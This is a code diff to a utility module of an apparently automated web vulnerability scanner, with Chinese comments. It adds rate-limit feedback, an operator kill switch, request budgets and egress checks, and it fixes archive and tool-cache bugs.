+    """HTTP 桶降速地板：操作者配置 RPS 的一半，绝不低于 0.5。"""
+    try:
+        return max(0.5, round(float(settings.rps or 3.0) * 0.5, 3))
+    except Exception:  # noqa: BLE001
+        return 0.5
+
+
+def _http_bucket_feedback(url: str, status) -> None:
+    """按响应状态给 HTTP 桶记账（只计数 + 429/5xx 温和降速）。
+
+    刻意不调用 impl.record_success：AdaptiveRateLimiter.record_success 在成功率 >0.9
+    时会把 qps ×1.5 抬升，那是 LLM 桶的 AIMD 语义；HTTP 目标侧共用会在一次顺畅的
+    资产普查后把发包速率翻倍，突破操作者配置口径。
+    """
+    try:
+        # _http_stats 挂在**代理层**（_RateLimiter 实例）而非 impl 上：impl 是懒加载的
+        # AdaptiveRateLimiter，首次 acquire 前为 None；计数器必须立即可见。
+        _stats = getattr(_global_rate_limit, "_http_stats", None)
+        if not isinstance(_stats, dict):
+            return
+        try:
+            _st = int(status or 0)
+        except Exception:  # noqa: BLE001
+            _st = 0
+        if _st == 429 or _st >= 500:
+            _stats["failure"] += 1
+            _cur = float(getattr(_global_rate_limit, "rate", 0.0) or 0.0)
+            if _cur > 0:
+                _new = max(_http_bucket_qps_floor(), round(_cur * 0.7, 3))
+                if _new < _cur:
+                    _global_rate_limit.rate = _new
+        elif _st > 0:
+            _stats["success"] += 1
+    except Exception:  # noqa: BLE001 - 记账失败绝不影响请求
+        pass
+
+
+def http_rate_limit_stats() -> Dict[str, float]:
+    """HTTP 限流桶可观测快照（诊断/报告用，只读）。"""
+    _stats = dict(getattr(_global_rate_limit, "_http_stats", {}) or {})
+    try:
+        _rps = float(settings.rps or 0.0)
+    except Exception:  # noqa: BLE001
+        _rps = 0.0
+    return {
+        "qps": float(getattr(_global_rate_limit, "rate", 0.0) or 0.0),
+        "rps_configured": _rps,
+        "qps_floor": _http_bucket_qps_floor(),
+        "acquire": float(_stats.get("acquire", 0) or 0),
+        "wait_s": float(_stats.get("wait_s", 0.0) or 0.0),
+        "success": float(_stats.get("success", 0) or 0),
+        "failure": float(_stats.get("failure", 0) or 0),
+    }
+
+
+def http_request_count(host: str) -> int:
+    """该 host 累计发出的 HTTP 请求数（诊断用）。"""
+    _h = str(host or "").strip()
+    if _h and "://" not in _h:
+        _h = "http://" + _h
+    return int(_HTTP_REQ_COUNT.get(_target_host(_h), 0))
+
+
+# ============================================================
 # 过程文件瘦身（2026-09-21，用户反馈"过程文件太多"）
 # ============================================================
 def _runtime_cache_dir() -> str:
@@ -1595,14 +2178,14 @@ def compact_runtime_artifacts(junk_max_age_h: float = 2.0,
     合并表（冷文件；源文件并入归档成功后即删源，幂等）：
       | 来源                              | 归档                       | 形式            |
       |-----------------------------------|----------------------------|-----------------|
-      | `logs/scan_*.log`                 | `logs/all.log`             | 文本顺序追加     |
+      | `logs/scan_*`                     | `logs/all.log`             | 文本顺序追加（0 字节壳直接删） |
       | `metrics/metrics_*.json`          | `metrics/all.jsonl`        | 每文件一行 JSON  |
       | `http_archive/*.jsonl`            | `http_archive/all.jsonl`   | 原生行追加       |
       | `agent_decisions/*.jsonl`         | `agent_decisions/archive.zip` | zip          |
       | `dag_dead_letter/*.jsonl`         | `dag_dead_letter/archive.zip` | zip          |
       | `baseline/*.json`、`ir/*.json`    | 各自 `archive.zip`          | zip             |
       | `persistence/*`（冷）             | `persistence/archive.zip`  | zip（保 3 个热） |
-      | `cookies/*.json`（冷）            | `cookies/archive.zip`      | zip（保 4 个热） |
+      | `cookies/*.json`（冷）            | **（不归档）**             | 仅数量上限：保 4 个热，多余删最旧 |
       | `reports/poc/*`（冷）             | `reports/poc_archive.zip`  | zip             |
       | `reports/report_*`（冷轮次）      | `reports/reports_archive.zip` | zip          |
       | 根目录杂项 + `*.tmp/.bak/.old`    | `_runtime_cache/misc_archive.zip` | zip      |
@@ -1610,6 +2193,11 @@ def compact_runtime_artifacts(junk_max_age_h: float = 2.0,
     为什么"能读回"的目录用 zip 而不是拼接：`dag_dead_letter/<scan_id>.jsonl`、
     `baseline/<slug>.json`、`persistence/*.db` 等会被代码按**文件名**读回，
     拼接会破坏按名读取；zip 保持"一个文件一份原始内容"，需要时解开即用。
+
+    `cookies/*.json` 是**唯一的例外**：它是认证素材，归档包不是读取路径，把 cookie jar
+    zip 起来再删源，下一轮只能对着壳扫描（历史上已退化过一次，见
+    `docs/records/incidents/2026-09-22-auth-material-archived.md`），所以这里只做数量上限。
+    披露口径见 `src/vulnclaw/core/data_retention.py` 与 `docs/DATA_RETENTION.md`。
 
     安全约束（两条，缺一不可）：
       - **先写后删**：归档写入并 flush/校验成功后才删源；中途异常保留源文件；
@@ -1833,6 +2421,33 @@ def compact_runtime_artifacts(junk_max_age_h: float = 2.0,
         """
         if not files:
             return
+        # 🔴 2026-10-19 P0（Windows 退出卡死根因）：**绝不吃自己**。
+        # `persistence/*` 这类宽 glob 会把**归档自身**（`archive.zip`）和它的
+        # 轮转包（`archive.<ts>.zip`）一起当冷文件收进来 ⇒ 每轮把上一轮的归档
+        # 重新 ZIP_DEFLATED 压进新归档 ⇒ 体积按「上一轮总量」线性叠加（实测
+        # pytest 里 seed 4MB、5 分钟滚到 3.2GB；真机 persistence archive 3.6GB、
+        # 单 tmp_path 17.7GB）。这段同步 IO 跑在 `_run_scan_with_exit_cleanup`
+        # 的 finally 最后一步（scan_main.py:757）⇒ 扫描日志全绿、报告已落盘，
+        # 但进程**永远不退出**（上一轮判据：Task-1 挂在 scan_main.py:757）。
+        # 过滤放在 `_zip_into` 这一层 ⇒ poc_archive / reports_archive /
+        # misc_archive 等所有归档路径**同时**免疫，不依赖每个调用点记得传 exclude。
+        # 只剔「同目录 + 同 stem」的自身/轮转包：别的目录里同名文件是过程数据，照收。
+        _d, _b = os.path.split(target)
+        _stem = os.path.splitext(_b)[0]
+        _filtered = []
+        for _p in files:
+            try:
+                _pd, _pb = os.path.split(_p)
+                if os.path.normcase(_pd) == os.path.normcase(_d) and (
+                        _pb == _b
+                        or (_pb.startswith(_stem + ".") and _pb.endswith(".zip"))):
+                    continue  # 归档自身或其轮转包 —— 绝不能成为自己的输入
+            except Exception:  # noqa: BLE001
+                pass
+            _filtered.append(_p)
+        files = _filtered
+        if not files:
+            return
         # 🔴 2026-10-06 P0：**必须把 files 传进去**。
         # 原实现是 `_roll_if_oversize(target)`（files 缺省 = ()）⇒
         #   轮转判据里 `_add = 0` ⇒ 变成「**现有归档体积 + 0 > 256MB**」
@@ -1972,9 +2587,14 @@ def compact_runtime_artifacts(junk_max_age_h: float = 2.0,
             #   keep=1 时轮转包是唯一一份，而它是「已超限内容」的原样打包
             #   ⇒ 体积与超限内容同量级（实测 128 B > 8 B 预算）
             #   ⇒ 只清「保留几个」不查「每个多大」⇒ 轮转只是把大文件换了名字。
-            _prune_rolls_by_budget(d, stem,
-                                   int(settings.runtime_roll_keep or 0),
-                                   _max_bytes, _max_mb)
+            # 🔴 2026-10-14 修 F821（真静默失能）：下面那条 logger.warning 原来
+            #   直接引用 `keep`，但本函数（`_enforce_archive_budget`）作用域里
+            #   从未定义过它 ⇒ 每次走到这条告警都先抛 NameError，
+            #   而 NameError 恰好被本块末尾那个 `except Exception: pass` 吞掉
+            #   ⇒ **「归档超限」告警从来没有真正打出来过**。
+            #   这里显式取值，与 `_prune_rolls_by_budget` 用同一个来源。
+            keep = int(settings.runtime_roll_keep or 0)
+            _prune_rolls_by_budget(d, stem, keep, _max_bytes, _max_mb)
             # ⚠️ 用「原始字节数」而不是 %.1f MB：
             #   实测2026-10-06，预算压到 1KB 验证时 %.1f MB 输出
             #   「实测 0.0 MB > 预算 0 MB」—— **两个 0，谁都看不出超了多少**。
@@ -2185,6 +2805,15 @@ async def _http_request(
     no_retry: bool = False,
     **kwargs
 ) -> Tuple[int, str, Dict]:
+    # 执行控制平面第一道闸：操作员全局急停（与 httpx 收口 http_client.py:638-641 同序 ——
+    # 急停最优先，先于 scope/egress/ssrf/dedup/breaker/budget）。命中时返回
+    # (0, 原因, {})，与既有 dedup/breaker/budget 三个前置短路**同型**：不抛异常、
+    # 不中断主流程，调用方按"未拿到答案"处理。
+    # 被急停拦下的请求**不消耗**预算（本检查排在最前，走不到下面的 _count_http_request）。
+    # 默认配置（KILL_SWITCH_FILE 为空串）= 不启用 ⇒ 零 import、零 stat、零行为变化。
+    _killed = _kill_switch_block_reason(url)
+    if _killed:
+        return 0, f"[REQUEST-KILLSWITCH] {_killed}", {}
     # E5.1 越界硬拦截：默认（allowed_scope 为空）放行，兼容旧行为；
     # 配置后仅白名单内主机可出网，越界请求直接抛 ScopeGuardError（不可被 LLM 绕过）。
     if settings.allowed_scope:
@@ -2208,17 +2837,36 @@ async def _http_request(
 
     # 2026-09-27：命中率为 0 时继续发请求只是放大浪费 —— 先过两道闸门
     _req_body = kwargs.get('data') if kwargs.get('data') is not None else kwargs.get('json')
-    if http_dedup_should_skip(method, url, _req_body, headers):
+    # 2026-10-17: no_dedup bypass. Evidence collection (three-variant differential)
+    # MUST re-observe the same URL: baseline/payload/invalid are deliberately compared
+    # against each other, and the scanner has usually already fetched the baseline.
+    # Without this bypass the baseline variant is skipped as a duplicate, the variant
+    # observation is incomplete, and baseline_comparison ends up empty -- exactly the
+    # 436/436 gap. Only evidence paths pass no_dedup; ordinary scanning is unchanged.
+    _no_dedup = bool(kwargs.pop('no_dedup', False))
+    if not _no_dedup and http_dedup_should_skip(method, url, _req_body, headers):
+        # 2026-10-20：命中回放记录时返回**第 1 次的真实响应**（仍然不出网），
+        # 否则退回原哨兵语义（无记录/过期/记录本身是哨兵 ⇒ 不重放、不编造）。
+        _replay = _dedup_replay(method, url, _req_body, headers)
+        if _replay is not None:
+            return _replay
         return 0, "[REQUEST-DEDUPLICATED] 与近期请求完全相同，已跳过", {}
     if http_breaker_tripped(url):
         return 0, "[REQUEST-BREAKER] %s 熔断冷却中，跳过（剩余 %.0fs）" % (
             _target_host(url), http_breaker_remaining(url)), {}
     if http_budget_exhausted(url):
+        # 2026-10-22 文案 bug 修复：原打印静态 settings 值（默认 0 ⇒ "上限 0"），
+        # 而实际生效的是 effective_http_budget（自动分档 300~80000）。
+        # 哨兵文本会被引擎当响应体做证据，报错值 = 误导复核者、也会掩盖真实预算口径。
         return 0, "[REQUEST-BUDGET] %s 已达单目标请求预算上限 %d，跳过" % (
-            _target_host(url), int(settings.http_max_requests_per_target or 0)), {}
+            _target_host(url), int(effective_http_budget(url))), {}
     _count_http_request(url)
 
-    await _global_rate_limit.acquire()
+    # 2026-10-22：本机回环豁免（FN3 主因之一）。全局 2 rps 与 per-engine 76.5s 预算
+    # 不相容：单引擎 ~33 请求、5 worker 并发时排队累计 790.68s，直接吃光 deadline。
+    # 回环目标（靶场/本地服务）无政策限速语义 ⇒ 跳过等待，但仍计数、仍过预算闸。
+    if not _is_loopback_host(_target_host(url)):
+        await _global_rate_limit.acquire()
 
     # 合规：任何请求路径都必须带配置的 User-Agent（政策强制，如 HackerOne 的
     # audibleresearcher_<h1name>），调用方未显式指定时兜底注入。
@@ -2298,8 +2946,10 @@ async def _http_request(
                 if isinstance(_result, tuple) and _result:
                     _st429 = int(_result[0] or 0)
                     if _st429 == 429:
+                        _http_bucket_feedback(url, _st429)
                         note_target_429(url)
                     elif 0 < _st429 < 400:
+                        _http_bucket_feedback(url, _st429)
                         note_target_ok()
                         note_target_success(url)
                     elif _st429 == 0 or _st429 >= 500:
@@ -2310,11 +2960,20 @@ async def _http_request(
                         # 实测（2026-09-30 本地靶场 local_lab）：72 个真值端点跑出 161 次
                         # 伪失败、2 个端点结论不可信。429 已在上方单独处理（AIMD 降速）。
                         note_target_fail(url)
+                        _http_bucket_feedback(url, _st429)
                     else:
                         # 其余 4xx：目标有响应 ⇒ 清零连续失败计数（熔断自愈）。
                         note_target_success(url)
             except Exception:  # noqa: BLE001
                 pass
+            # 2026-10-18：真实拿到响应后才登记去重（失败不登记，见 _dedup_mark），
+            # 证据/探针请求因此不会被同 URL 的基线请求换成哨兵。
+            # 2026-10-20：同一处顺带登记**可回放副本**（_dedup_resp_record）——
+            # 只多存一份 (status, text, headers)，不改出网决策；去重命中时由
+            # _dedup_replay 取回，避免把"和刚才一样的证据"降级成"没有证据"。
+            if not _no_dedup:
+                _dedup_mark(method, url, _req_body, headers)
+                _dedup_resp_record(method, url, _req_body, headers, _result)
             return _result
 
         except asyncio.TimeoutError as e:
@@ -2517,9 +3176,18 @@ def sync_get(url: str, **kwargs) -> Tuple[int, str, Dict]:
     if _proxy:
         kwargs.setdefault('proxies', {'http': _proxy, 'https': _proxy})
 
+    # 执行控制平面两道闸（与 httpx / aiohttp 两条通道**同序**：
+    # kill -> egress/ssrf -> budget）。本通道（requests 同步出口）此前两道闸都**没有**
+    # 执行点 ⇒ 同步出口可绕过急停与请求预算。判定/计数/落账全部复用既有唯一实现。
+    _killed = _kill_switch_block_reason(url)
+    if _killed:
+        return 0, f"[REQUEST-KILLSWITCH] {_killed}", {}
     _blocked = _egress_ssrf_block_reason(url)
     if _blocked:
         return 0, f"Blocked by egress/SSRF guard: {_blocked}", {}
+    _budget_blocked = _request_budget_block_reason(url)
+    if _budget_blocked:
+        return 0, f"[REQUEST-BUDGET] {_budget_blocked}", {}
 
     _t0 = time.perf_counter()
     try:
@@ -2552,9 +3220,18 @@ def sync_post(url: str, **kwargs) -> Tuple[int, str, Dict]:
     if _proxy:
         kwargs.setdefault('proxies', {'http': _proxy, 'https': _proxy})
 
+    # 执行控制平面两道闸（与 httpx / aiohttp 两条通道**同序**：
+    # kill -> egress/ssrf -> budget）。本通道（requests 同步出口）此前两道闸都**没有**
+    # 执行点 ⇒ 同步出口可绕过急停与请求预算。判定/计数/落账全部复用既有唯一实现。
+    _killed = _kill_switch_block_reason(url)
+    if _killed:
+        return 0, f"[REQUEST-KILLSWITCH] {_killed}", {}
     _blocked = _egress_ssrf_block_reason(url)
     if _blocked:
         return 0, f"Blocked by egress/SSRF guard: {_blocked}", {}
+    _budget_blocked = _request_budget_block_reason(url)
+    if _budget_blocked:
+        return 0, f"[REQUEST-BUDGET] {_budget_blocked}", {}
 
     _t0 = time.perf_counter()
     try:
@@ -2660,9 +3337,36 @@ async def run_cmd_async(cmd: List[str], timeout: int = 120) -> Tuple[int, str, s
 # 工具路径
 # ============================================================
 _TOOL_CACHE = {}
+#: 工具解析缓存的新鲜度指纹（2026-10-14 平台化改造，见 `tool_env_fingerprint`）。
+#: 注意：`_TOOL_CACHE` **必须保持是普通 dict** —— `tests/test_tool_path_resolution.py`
+#: 的 autouse fixture 直接 `.clear()` 它，并有 `isinstance(..., dict)` 的结构断言。
+_TOOL_CACHE_STAMP = None
 # 已提示过的缺失工具，避免刷屏
 _TOLD_MISSING = set()
 THIRDPARTY_SETUP_HINT = "运行  python scan.py setup --download-thirdparty  自动下载补齐"
+
+
+def tool_env_fingerprint():
+    """工具「解析环境」的目录指纹：`thirdparty/` 与 venv `Scripts`/`bin` 的 mtime_ns。
+
+    2026-10-14 平台化改造（扩展性）：此前 `_TOOL_CACHE` 是**永久缓存**，且
+    **负结果（None）同样被永久记住** ⇒ 进程运行期间往 `thirdparty/` 拷入新工具后，
+    `get_tool_path` / `tool_available` 仍返回 None，直到**重启进程**才可见。
+    对「拷一个二进制 + 声明一条 YAML 即可扩展」的平台目标而言这是硬阻塞。
+
+    只取这两个目录**自身**的 mtime（不递归、不遍历），代价是两次 `os.stat`，
+    相对 `get_tool_path` 内部本就要做的 `shutil.which`（多次 stat + PATH 扫描）
+    可忽略。**不做节流**：节流会引入时序不确定性，而本函数是纯观测，无副作用。
+
+    目录不存在 → 记 0（保持确定性，不抛异常）。
+    """
+    stamps = []
+    for d in (str(settings.thirdparty_dir), _interpreter_bin_dir() or ""):
+        try:
+            stamps.append(os.stat(d).st_mtime_ns)
+        except OSError:
+            stamps.append(0)
+    return tuple(stamps)
 
 
 # =====================================================================
@@ -2746,17 +3450,11 @@ THIRDPARTY_TOOLS = [
         },
     },
     # -------- 爬虫/历史数据工具（方案②：补全真扫缺件；下载失败自动降级，不阻塞） --------
-    {
-        "name": "waybackurls",
-        "ver": "0.1.0",
-        "owner": "tomnomnom",
-        "repo": "waybackurls",
-        "bin": {
-            "win": "waybackurls.exe",
-            "linux": "waybackurls",
-            "darwin": "waybackurls",
-        },
-    },
+    # 2026-10-15 移除 waybackurls / gospider / waybackrobots 下载条目 —— 见
+    # _runtime_cache/verify/acc/TOOLS_10_GAP.md §4/§5/§6：三者与 gau、katana/rad 冗余
+    # （waybackurls 实测 12.4s → 0 行；waybackrobots 0.1–0.2s → 0 行 = 未发网络请求；
+    #  gospider 是 katana/rad 之外的边际第三个爬虫），且已从治目与全部清单删除 ⇒
+    # 一并移除下载条目，避免 `--download-thirdparty` 继续把已退役的工具装回来。
     {
         "name": "gau",
         "ver": "2.0.9",
@@ -2766,17 +3464,6 @@ THIRDPARTY_TOOLS = [
             "win": "gau.exe",
             "linux": "gau",
             "darwin": "gau",
-        },
-    },
-    {
-        "name": "gospider",
-        "ver": "1.1.6",
-        "owner": "jaeles-project",
-        "repo": "gospider",
-        "bin": {
-            "win": "gospider.exe",
-            "linux": "gospider",
-            "darwin": "gospider",
         },
     },
     {
@@ -2826,18 +3513,6 @@ THIRDPARTY_TOOLS = [
             "win": "anew.exe",
             "linux": "anew",
             "darwin": "anew",
-        },
-    },
-    {
-        # ⚠️ 上游不是 tomnomnom 而是 mhmdiaa（最初查错 repo，tomnomnom/waybackrobots 是 404）
-        "name": "waybackrobots",
-        "ver": "1.0.1",
-        "owner": "mhmdiaa",
-        "repo": "waybackrobots",
-        "bin": {
-            "win": "waybackrobots.exe",
-            "linux": "waybackrobots",
-            "darwin": "waybackrobots",
         },
     },
 ]
@@ -2918,7 +3593,7 @@ def _tp_fetch_text(url: str, timeout: int = 30) -> Optional[str]:
 
 
 # 只对确认发布 <repo>_<ver>_checksums.txt 的官方源做硬校验
-# （2026-09-05 实测：PD/ffuf 命名正确；trivy 该命名 404，tomnomnom/gau/gospider 不发布 → 均不硬校验）
+# （2026-09-05 实测：PD/ffuf 命名正确；trivy 该命名 404，tomnomnom/gau 不发布 → 均不硬校验）
 _TP_CHECKSUM_OWNERS = {"projectdiscovery", "ffuf"}
 
 
@@ -3050,27 +3725,18 @@ def _tp_release_url(tool: dict) -> tuple[str, str]:
     #   删掉它会让 waybackurls 的下载 URL 规则失效（被 tests/test_tool_health.py::
     #   test_waybackurls_tomnomnom_rule 当场抓住）。本分支按 {repo} 拼 URL、**与具体工具无关**，
     #   属通用规则：assetfinder 下线完全不影响它 ⇒ 恢复。
-    # -------- mhmdiaa 系（waybackrobots）--------
-    # 命名规律：<repo>-v<ver>-<os>-<arch>.<ext>
-    # ⚠️ 注意版本号**带 v 前缀**（`waybackrobots-v1.0.1-windows-amd64.zip`），
-    # 与 tomnomnom 系的 `{repo}-{os}-{arch}-{ver}.ext` 不同，不能复用同一分支。
-    if owner == "mhmdiaa":
-        os_name = {"win": "windows", "linux": "linux", "darwin": "darwin"}[os_key]
-        ext = "zip" if os_key == "win" else "tar.gz"
-        url = (
-            f"https://github.com/{owner}/{repo}/releases/download/"
-            f"v{ver}/{repo}-v{ver}-{os_name}-{arch}.{ext}"
-        )
-        return url, ext
+    # 2026-10-15 移除 mhmdiaa 系分支（原 waybackrobots）—— 该工具已从治目与全部清单删除，
+    #   本分支全仓零引用（THIRDPARTY_TOOLS 无条目、无测试覆盖）⇒ 一并删除。
+    #   命名规律留存备查：<repo>-v<ver>-<os>-<arch>.<ext>（版本号带 v 前缀，与下系不同）。
 
     if owner == "tomnomnom":
         # 命名规律：<repo>-<os>-<arch>-<ver>.<ext>
         # ⚠️ 扩展名**随工具/版本而变**，实测（GitHub API 核对 2026-09-17）：
-        #   waybackurls 0.1.0 → .tgz   （早期统一用 tgz）
+        #   waybackurls 0.1.0 → .tgz（该工具已退役，但此路径仍被 tests/test_tool_health.py::test_waybackurls_tomnomnom_rule 钉住）
         #   unfurl      0.4.3 → .zip   （较新版本已改为 zip）
         #   anew        0.1.1 → .zip
         # 故不能写死 tgz —— 写死会让 unfurl/anew 下载 404。
-        _ext = "zip" if repo in ("unfurl", "anew", "fff") else "tgz"
+        _ext = "zip" if repo in ("unfurl", "anew") else "tgz"
         os_name = {"win": "windows", "linux": "linux", "darwin": "darwin"}[os_key]
         url = (
             f"https://github.com/{owner}/{repo}/releases/download/"
@@ -3565,6 +4231,18 @@ def get_tool_path(tool_name: str) -> Optional[str]:
     ⇒ SAST 能力恒为 0（且日志打 ✅，属"✅ 型静默失能"）。
     同型受害者：pip-audit / ruff / mypy / pytest 等**凡是 pip 装的**。
     """
+    global _TOOL_CACHE_STAMP
+    _stamp = tool_env_fingerprint()
+    if _stamp != _TOOL_CACHE_STAMP:
+        # 目录 mtime 变了（新拷入/删除工具）⇒ 缓存整体作废（含负结果）。
+        # 这样「运行期新增工具」立即可见，无需重启进程。
+        if _TOOL_CACHE_STAMP is not None:
+            logger.debug(
+                f"🔄 工具目录已变化（{_TOOL_CACHE_STAMP} → {_stamp}），工具路径缓存失效"
+            )
+        _TOOL_CACHE.clear()
+        _TOLD_MISSING.clear()
+        _TOOL_CACHE_STAMP = _stamp
     if tool_name in _TOOL_CACHE:
         return _TOOL_CACHE[tool_name]
 
@@ -4139,6 +4817,23 @@ def _params_of_endpoint(item) -> list:
     return [p.split("=", 1)[0] for p in _u.split("?", 1)[1].split("&") if "=" in p]
 
 
+# 校准端点（calibration routes）闸门 —— 2026-10-19
+# scripts/local_lab.py 把 /__baseline__（EXPECTED_FINDINGS ground-truth 校准路由）挂在首页
+# <a> 上被爬虫收进端点池，引擎对校准端点正常产出攻击 finding ⇒ 3 条 High 假阳性
+# （lfi/deser/ssrf，url=http://127.0.0.1:8090/__baseline__）。校准路由只服务于对账、
+# 不是攻击面：在写池单一收口 merge_endpoints() 统一剔除（phases_recon 四处合流全走此函数）。
+_CALIBRATION_ENDPOINT_SEGMENTS = frozenset({"__baseline__"})
+
+
+def _is_calibration_endpoint(url) -> bool:
+    """URL 的任一路径段命中校准段名即视为校准端点（query/fragment 不参与）。"""
+    try:
+        _path = urllib.parse.urlsplit(str(url or "")).path or ""
+    except ValueError:
+        return False
+    return any(_seg in _CALIBRATION_ENDPOINT_SEGMENTS for _seg in _path.split("/") if _seg)
+
+
 def merge_endpoints(existing, new, limit: int = 0) -> list:
     """按 `endpoint_key` 去重**合并**端点池，统一输出 `{"url","params"}` 字典形态。
 
@@ -4156,6 +4851,10 @@ def merge_endpoints(existing, new, limit: int = 0) -> list:
             # 2026-09-22：模板 URL 闸门（`<%- id %>` 这类前端模板占位符被当真实端点，
             # 真机请求直接 400 ⇒ 白烧请求与 90s 超时）。判据见 looks_like_template_url。
             if looks_like_template_url(_u):
+                continue
+            # 2026-10-19：校准端点闸门（/__baseline__ 这类 ground-truth 路由不进攻击面，
+            # 引擎对它的产出全是假阳性）。判据见 _is_calibration_endpoint。
+            if _is_calibration_endpoint(_u):
                 continue
             _k = endpoint_key(_u) or _u
             _ps = _params_of_endpoint(_it)
